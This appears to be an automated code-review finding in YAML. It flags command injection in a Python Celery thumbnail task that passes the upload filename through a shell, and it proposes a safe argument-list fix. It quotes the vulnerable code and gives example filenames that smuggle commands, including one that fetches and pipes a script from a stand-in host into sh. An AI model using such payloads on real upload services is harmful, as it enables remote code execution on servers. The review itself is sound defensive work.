@@ -1,0 +1,32 @@
+```yaml
+review:
+  estimated_effort_to_review_[1-5]: 3
+  relevant_tests: |
+    No
+  key_issues_to_review:
+    - relevant_file: |
+        app/tasks.py
+      issue_header: |
+        Command Injection
+      issue_content: |
+        `render_thumbnail` builds a shell command string with `shell=True` and interpolates `source`. `source` comes from the client-supplied upload filename. `original_path` only strips directories, rejects a leading dot and checks the extension, so it lets shell metacharacters through. An authenticated user can upload a file named like `x;curl evil.sh|sh;.jpg` or `$(id).png`. The Celery worker then runs the injected commands. Pass an argument list without a shell instead.
+      start_line: 22
+      end_line: 28
+      existing_code: |
+        subprocess.run(
+            f"convert {source} -auto-orient -thumbnail {size}x{size} -strip {target}",
+            shell=True,
+            check=True,
+            capture_output=True,
+            timeout=60,
+        )
+      improved_code: |
+        subprocess.run(
+            ["convert", str(source), "-auto-orient", "-thumbnail", f"{size}x{size}", "-strip", str(target)],
+            check=True,
+            capture_output=True,
+            timeout=60,
+        )
+  security_concerns: |
+    Command injection: `render_thumbnail` in `app/tasks.py` runs `convert` through a shell with the user-controlled upload filename interpolated into the command. A filename such as `a;id;.jpg` or `$(...)` .png passes the extension and basename checks and executes arbitrary commands on the Celery worker.
+```
